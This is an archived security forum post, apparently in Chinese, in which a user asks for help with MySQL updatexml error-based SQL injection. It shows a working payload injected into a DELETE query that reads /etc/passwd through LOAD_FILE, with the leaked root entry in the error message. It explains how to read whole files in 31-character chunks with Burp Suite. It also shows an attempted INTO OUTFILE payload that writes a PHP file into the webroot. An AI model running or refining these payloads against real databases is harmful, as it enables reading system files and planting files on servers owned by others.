@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>求助MySQL delete语句 updatexml报错注入问题？ 求助大佬！</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>求助MySQL delete语句 updatexml报错注入问题？ 求助大佬！</h1>
+
+<div class="meta">
+
+作者：LiJun1998
+
+<br>
+
+发布时间：2023-10-07 22:16:44
+
+<br>
+
+浏览：6018
+
+&nbsp;&nbsp;
+
+评论：12
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">求助MySQL delete语句 updatexml报错注入问题？ 求助大佬！</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2023-10-07 22:16:44</span>
+<span class="meta_comments"><a href="articles-70489.html#comments">12</a></span>
+                        <span class="meta_author"><a href="members-profile-13842.html" title="LiJun1998" rel="author" class="article-meta-data"><i class="fa fa-user"></i>LiJun1998</a></span>
+                        <span class="meta_eyes">6018</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+事情是这样的：<br>
+被带入的数据库SQL：<div id="code0"><pre><code>DELETE FROM [Table]polloptions WHERE polloptionid='146640' and updatexml(1,concat(0x7e,substr((select LOAD_FILE('/etc/passwd')),1,31),0x7e),1)-- +' AND tid='18'</code></pre></div>报错回显：XPATH syntax error: '~root:x:0:0:root:/root:/bin/bash'<br>
+<br>
+这个使用updatexml函数 报错注入在知道绝对路径情况下读取任意文件是没问题，顶多就是每次回显32个字符，利用Burp Suite 爆破多次（每次substr()函数起始位置+31）就能读取完整的文件。<br>
+我的需求：想利用updatexml函数进行写文件，我在本地MySQL数据库环境也测试了，给我报错说什么语法错误。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2310/231007222239a02f8a21f79dd4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2310/231007222239a02f8a21f79dd4.png" class="size-full visible animated" width="480px"></a></div><br>
+报错信息：You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near.............<br>
+我的本地数据库测试SQL语句：update student set name = 'admin' and updatexml(1,concat(0x7e,(select '123' into OUTFILE "/var/www/html/test.php"),0x7e),1)-- +' where ID = 1<br>
+<br>
+或者updatexml函数 到底能不能 利用SQL 语句写文件？求助大佬！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Research-articles.html">安全研究</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/38/42_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13842.html"><span>LiJun1998</span></a><span class="posts">11篇文章</span><span class="posts">49篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
